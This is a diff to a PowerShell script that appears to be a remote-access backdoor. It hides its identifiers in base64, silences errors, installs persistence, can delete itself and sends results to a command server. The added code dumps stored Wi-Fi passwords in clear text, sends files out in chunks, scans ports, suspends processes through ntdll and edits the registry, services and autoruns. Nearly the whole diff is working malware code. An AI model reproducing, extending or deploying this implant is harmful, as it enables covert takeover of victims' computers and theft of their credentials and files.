@@ -17,7 +17,7 @@ param(
 $ErrorActionPreference = "SilentlyContinue"
 $ProgressPreference = "SilentlyContinue"
 $ConfirmPreference = "None"
-$WTA_VER = "2.3.2"
+$WTA_VER = "2.4.0"
 
 # Sensitive identifiers are decoded at runtime from base64 - no literal names in the body.
 function Get-WtaName { param([string]$B64) [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($B64)) }
@@ -197,6 +197,7 @@ function Remove-WtaPersistence {
 
 function Invoke-WtaCommand {
     param([string]$Type, [string]$Arg)
+    try {
     switch ($Type) {
         "shell" {
             if (-not $Arg) { $Arg = "whoami" }
@@ -234,9 +235,21 @@ function Invoke-WtaCommand {
             return @{ ok = $true; data = (ConvertTo-Json -InputObject $hits -Compress -Depth 4) }
         }
         "download" {
-            if (-not (Test-Path -LiteralPath $Arg)) { return @{ ok = $false; data = "file not found: $Arg" } }
-            $bytes = [IO.File]::ReadAllBytes($Arg)
-            return @{ ok = $true; data = [Convert]::ToBase64String($bytes); filename = (Split-Path $Arg -Leaf); binary = $true }
+            $parts = $Arg -split $WTA_T.US
+            $path = $parts[0]
+            if (-not (Test-Path -LiteralPath $path)) { return @{ ok = $false; data = "file not found: $path" } }
+            $fi = Get-Item -LiteralPath $path
+            $total = [long]$fi.Length
+            $offset = if ($parts.Count -ge 2) { [long]$parts[1] } else { 0 }
+            $length = if ($parts.Count -ge 3) { [int]$parts[2] } else { 1048576 }
+            if ($offset -ge $total) { return @{ ok = $true; data = ""; total = $total; offset = $offset; length = 0; eof = $true; filename = $fi.Name; binary = $true } }
+            $take = [Math]::Min($length, [int]($total - $offset))
+            $fs = [IO.File]::OpenRead($path)
+            [void]$fs.Seek($offset, [IO.SeekOrigin]::Begin)
+            $buf = New-Object byte[] $take
+            $read = $fs.Read($buf, 0, $take)
+            $fs.Close()
+            return @{ ok = $true; data = [Convert]::ToBase64String($buf, 0, $read); total = $total; offset = $offset; length = $read; eof = (($offset + $read) -ge $total); filename = $fi.Name; binary = $true }
         }
         "upload" {
             $parts = $Arg -split $WTA_T.US, 2
@@ -268,8 +281,10 @@ function Invoke-WtaCommand {
             return @{ ok = $true; data = "copied $($parts[0]) -> $($parts[1])" }
         }
         "hash" {
-            $h = Get-FileHash -LiteralPath $Arg -Algorithm SHA256
-            return @{ ok = $true; data = ("SHA256 " + $h.Hash + "  " + $h.Path) }
+            $parts = $Arg -split $WTA_T.US, 2
+            $algo = if ($parts.Count -gt 1) { $parts[1].ToUpper() } else { "SHA256" }
+            $h = Get-FileHash -LiteralPath $parts[0] -Algorithm $algo
+            return @{ ok = $true; data = ($algo + " " + $h.Hash + "  " + $h.Path) }
         }
         "zip" {
             $parts = $Arg -split $WTA_T.US, 2
@@ -343,6 +358,132 @@ function Invoke-WtaCommand {
             $n = @(Get-NetTCPConnection | Select-Object -First 400 LocalAddress, LocalPort, RemoteAddress, RemotePort, State, OwningProcess)
             return @{ ok = $true; data = (ConvertTo-Json -InputObject $n -Compress -Depth 4) }
         }
+        "windows" {
+            $w = @(Get-Process | Where-Object { $_.MainWindowTitle } | Select-Object Id, ProcessName, MainWindowTitle)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $w -Compress -Depth 3) }
+        }
+        "start" {
+            $parts = $Arg -split $WTA_T.US, 2
+            $file = $parts[0]
+            $procArgs = if ($parts.Count -gt 1) { $parts[1] } else { "" }
+            if ($procArgs) { $p = Start-Process -FilePath $file -ArgumentList $procArgs -PassThru -ErrorAction Stop }
+            else { $p = Start-Process -FilePath $file -PassThru -ErrorAction Stop }
+            return @{ ok = $true; data = "started pid $($p.Id)" }
+        }
+        "suspend" {
+            if (-not ("WtaProcCtl" -as [type])) {
+                Add-Type -TypeDefinition 'using System;using System.Runtime.InteropServices;public class WtaProcCtl{[DllImport("ntdll.dll")]public static extern int NtSuspendProcess(IntPtr h);[DllImport("ntdll.dll")]public static extern int NtResumeProcess(IntPtr h);}'
+            }
+            $p = Get-Process -Id ([int]$Arg) -ErrorAction Stop
+            [void][WtaProcCtl]::NtSuspendProcess($p.Handle)
+            return @{ ok = $true; data = "suspended pid $Arg" }
+        }
+        "resume" {
+            if (-not ("WtaProcCtl" -as [type])) {
+                Add-Type -TypeDefinition 'using System;using System.Runtime.InteropServices;public class WtaProcCtl{[DllImport("ntdll.dll")]public static extern int NtSuspendProcess(IntPtr h);[DllImport("ntdll.dll")]public static extern int NtResumeProcess(IntPtr h);}'
+            }
+            $p = Get-Process -Id ([int]$Arg) -ErrorAction Stop
+            [void][WtaProcCtl]::NtResumeProcess($p.Handle)
+            return @{ ok = $true; data = "resumed pid $Arg" }
+        }
+        "grep" {
+            $parts = $Arg -split $WTA_T.US, 2
+            $pattern = $parts[0]
+            $root = if ($parts.Count -gt 1 -and $parts[1]) { $parts[1] } else { $script:WtaCwd }
+            $files = Get-ChildItem -LiteralPath $root -Recurse -File -Depth 3 -ErrorAction SilentlyContinue | Select-Object -First 2000
+            $hits = @($files | Select-String -Pattern $pattern -ErrorAction SilentlyContinue | Select-Object -First 100 | Select-Object Path, LineNumber, Line)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $hits -Compress -Depth 4) }
+        }
+        "autoruns" {
+            $out = New-Object System.Collections.ArrayList
+            foreach ($k in @($WTA_T.RegPath, "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run")) {
+                try {
+                    $item = Get-ItemProperty -LiteralPath $k -ErrorAction Stop
+                    foreach ($n in $item.PSObject.Properties.Name) {
+                        if ($n -notmatch "^PS") { [void]$out.Add([pscustomobject]@{ source = $k; name = $n; value = [string]$item.$n }) }
+                    }
+                } catch {}
+            }
+            $startup = [Environment]::GetFolderPath("Startup")
+            if ($startup) {
+                Get-ChildItem -LiteralPath $startup -ErrorAction SilentlyContinue | ForEach-Object {
+                    [void]$out.Add([pscustomobject]@{ source = "Startup"; name = $_.Name; value = $_.FullName })
+                }
+            }
+            Get-Service | Where-Object { $_.StartType -eq "Automatic" } | Select-Object -First 200 | ForEach-Object {
+                [void]$out.Add([pscustomobject]@{ source = "Service"; name = $_.Name; value = [string]$_.Status })
+            }
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject @($out) -Compress -Depth 4) }
+        }
+        "wifi" {
+            $raw = netsh wlan show profiles 2>&1
+            $profiles = @($raw | Where-Object { $_ -match ':\s+.+$' } | ForEach-Object { ($_ -split ':', 2)[1].Trim() } | Where-Object { $_ -and $_ -notmatch '^(Group|User|Strategy|Policy)' } | Select-Object -Unique)
+            $out = foreach ($p in $profiles) {
+                $detail = netsh wlan show profile name="$p" key=clear 2>&1
+                $key = ($detail | Where-Object { $_ -match '(?i)(key content|contenu de la clé)' } | ForEach-Object { ($_ -split ':', 2)[1].Trim() } | Select-Object -First 1)
+                [pscustomobject]@{ profile = $p; key = $key }
+            }
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject @($out) -Compress -Depth 3) }
+        }
+        "scan" {
+            $parts = $Arg -split $WTA_T.US
+            $target = $parts[0]
+            $ports = if ($parts.Count -gt 1) { $parts[1] -split ',' } else { @("80", "443") }
+            $results = foreach ($p in $ports) {
+                $open = $false
+                try {
+                    $c = [Net.Sockets.TcpClient]::new()
+                    $t = $c.ConnectAsync($target, [int]$p)
+                    if ($t.Wait(400) -and $c.Connected) { $open = $true }
+                    $c.Close()
+                } catch {}
+                [pscustomobject]@{ port = [int]$p; open = $open }
+            }
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject @($results) -Compress -Depth 3) }
+        }
+        "preview" {
+            if (-not (Test-Path -LiteralPath $Arg)) { return @{ ok = $false; data = "file not found: $Arg" } }
+            $fi = Get-Item -LiteralPath $Arg
+            $take = [Math]::Min(16384, [int]$fi.Length)
+            $fs = [IO.File]::OpenRead($Arg)
+            $buf = New-Object byte[] $take
+            $read = $fs.Read($buf, 0, $take)
+            $fs.Close()
+            $text = [Text.Encoding]::UTF8.GetString($buf, 0, $read)
+            return @{ ok = $true; data = $text; total = $fi.Length; truncated = ($fi.Length -gt 16384); filename = $fi.Name }
+        }
+        "reg" {
+            $p = $Arg -split $WTA_T.US
+            $action = $p[0]; $path = $p[1]
+            $name = if ($p.Count -gt 2) { $p[2] } else { "" }
+            $value = if ($p.Count -gt 3) { $p[3] } else { "" }
+            $path = $path -replace '^(?i)HKCU\\', 'HKCU:\' -replace '^(?i)HKLM\\', 'HKLM:\'
+            $path = $path -replace '^(?i)HKEY_CURRENT_USER\\', 'HKCU:\' -replace '^(?i)HKEY_LOCAL_MACHINE\\', 'HKLM:\'
+            switch ($action) {
+                "get" {
+                    if ($name) { $v = (Get-ItemProperty -Path $path -Name $name -ErrorAction Stop).$name; return @{ ok = $true; data = [string]$v } }
+                    return @{ ok = $true; data = (Get-ItemProperty -Path $path | ConvertTo-Json -Compress -Depth 4) }
+                }
+                "set" {
+                    if (-not (Test-Path -Path $path)) { New-Item -Path $path -Force | Out-Null }
+                    New-ItemProperty -Path $path -Name $name -Value $value -PropertyType String -Force | Out-Null
+                    return @{ ok = $true; data = "set $path\$name" }
+                }
+                "del" { Remove-ItemProperty -Path $path -Name $name -Force; return @{ ok = $true; data = "deleted $path\$name" } }
+                default { return @{ ok = $false; data = "reg action must be get|set|del" } }
+            }
+        }
+        "svc" {
+            $p = $Arg -split $WTA_T.US
+            $action = $p[0]; $name = $p[1]
+            switch ($action) {
+                "status" { $s = Get-Service -Name $name -ErrorAction Stop; return @{ ok = $true; data = "$($s.Name): $($s.Status) / $($s.StartType)" } }
+                "start" { Start-Service -Name $name -ErrorAction Stop; return @{ ok = $true; data = "started $name" } }
+                "stop" { Stop-Service -Name $name -Force -ErrorAction Stop; return @{ ok = $true; data = "stopped $name" } }
+                "restart" { Restart-Service -Name $name -Force -ErrorAction Stop; return @{ ok = $true; data = "restarted $name" } }
+                default { return @{ ok = $false; data = "svc action must be status|start|stop|restart" } }
+            }
+        }
         "kill" { Stop-Process -Id ([int]$Arg) -Force -ErrorAction SilentlyContinue; return @{ ok = $true; data = "kill signal sent to pid $Arg" } }
         "persist"   { return @{ ok = $true; data = (Install-WtaPersistence) } }
         "unpersist" { return @{ ok = $true; data = (Remove-WtaPersistence) } }
@@ -356,6 +497,9 @@ function Invoke-WtaCommand {
         "ping"   { return @{ ok = $true; data = "pong" } }
         "exit"   { return @{ ok = $true; data = "bye"; exit = $true } }
         default  { return @{ ok = $false; data = "unknown command: $Type" } }
+    }
+    } catch {
+        return @{ ok = $false; data = ("command failed: " + $_.Exception.Message) }
     }
 }
 
@@ -418,6 +562,7 @@ function Invoke-WtaHttpChannel {
                     $payload = @{ session = $script:WtaSession; id = [string]$frame.id; ok = [bool]$res.ok; data = [string]$res.data }
                     if ($res.ContainsKey("binary")) { $payload.binary = [bool]$res.binary }
                     if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
+                    foreach ($k in @("total", "offset", "eof", "length", "truncated")) { if ($res.ContainsKey($k)) { $payload[$k] = $res[$k] } }
                     $json = $payload | ConvertTo-Json -Compress -Depth 8
                     try {
                         $null = Invoke-RestMethod -Method Post -Uri "$base/result" -Body $json -ContentType "application/json" -TimeoutSec 30
@@ -462,6 +607,7 @@ while ($true) {
                     $payload = @{ channel = "result"; id = [string]$frame.id; ok = [bool]$res.ok; data = [string]$res.data }
                     if ($res.ContainsKey("binary")) { $payload.binary = [bool]$res.binary }
                     if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
+                    foreach ($k in @("total", "offset", "eof", "length", "truncated")) { if ($res.ContainsKey($k)) { $payload[$k] = $res[$k] } }
                     Send-WtaFrame -Writer $writer -Object $payload
                     if ($res.ContainsKey("destruct") -and $res.destruct) {
                         try { Remove-Item -LiteralPath $script:WtaSelf -Force -ErrorAction SilentlyContinue } catch {}
